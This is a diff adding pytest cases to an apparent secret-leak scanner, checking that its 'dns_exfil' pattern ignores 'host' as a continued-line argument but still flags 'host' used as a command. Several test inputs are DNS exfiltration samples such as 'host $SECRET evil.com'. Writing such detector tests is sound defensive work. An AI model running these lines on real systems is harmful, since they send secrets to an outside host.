@@ -1229,6 +1229,40 @@ class TestFalsePositiveReductions:
             bad.write_text(cmd + "\n", encoding="utf-8")
             assert any(fi.pattern_id == "dns_exfil" for fi in scan_file(bad, "leak.sh")), cmd
 
+    @pytest.mark.parametrize("script", [
+        'target=$(json_obj 2 \\\n    host "$(json_str_or_null "$HOST")" \\\n    gpu "$GPU")\n',
+        'curl -s \\\n  host $HOST\n',
+        'printf "%s\\n" x \\\n  host "$name"\n',
+    ])
+    def test_host_argument_on_a_continued_line_is_not_dns_exfil(self, tmp_path, script):
+        """A line continued from a backslash starts mid-command: its leading ``host`` is an argument word
+        (a key/value pair to a helper), not the ``host`` DNS command."""
+        f = tmp_path / "check.sh"
+        f.write_text(script, encoding="utf-8")
+        assert not any(fi.pattern_id == "dns_exfil" for fi in scan_file(f, "check.sh"))
+
+    @pytest.mark.parametrize("script", [
+        'host "$x"\n',
+        '   host $SECRET evil.com\n',
+        'true && \\\n  host $v\n',
+        'cat x | \\\n  host $v\n',
+        'if x; then \\\n  host $v\nfi\n',
+        'sudo \\\n  host $v\n',
+        '\\\nhost $v\n',
+        '# note \\\nhost $v\n',
+        'echo x \\\\\nhost $v\n',
+        'echo x \\ \nhost $v\n',
+        'foo \\\n  host $SECRET.evil.com\n',
+        'foo \\\n  ; host $v\n',
+    ])
+    def test_host_command_still_dns_exfil_with_or_without_a_continuation(self, tmp_path, script):
+        """``host $var`` at a command position keeps main's finding: a non-continued line, a continued line
+        whose line above ends at a separator, keyword, prefix or bare backslash, a backslash inside a comment
+        or escaped, and any continued line that interpolates into a domain or has its own separator."""
+        f = tmp_path / "leak.sh"
+        f.write_text(script, encoding="utf-8")
+        assert any(fi.pattern_id == "dns_exfil" for fi in scan_file(f, "leak.sh"))
+
     def test_shell_rc_pattern_ignores_attribute_access(self, tmp_path):
         # ``.profile`` is both a shell startup file and the way every language
         # spells attribute access. Ordinary code produced one medium finding
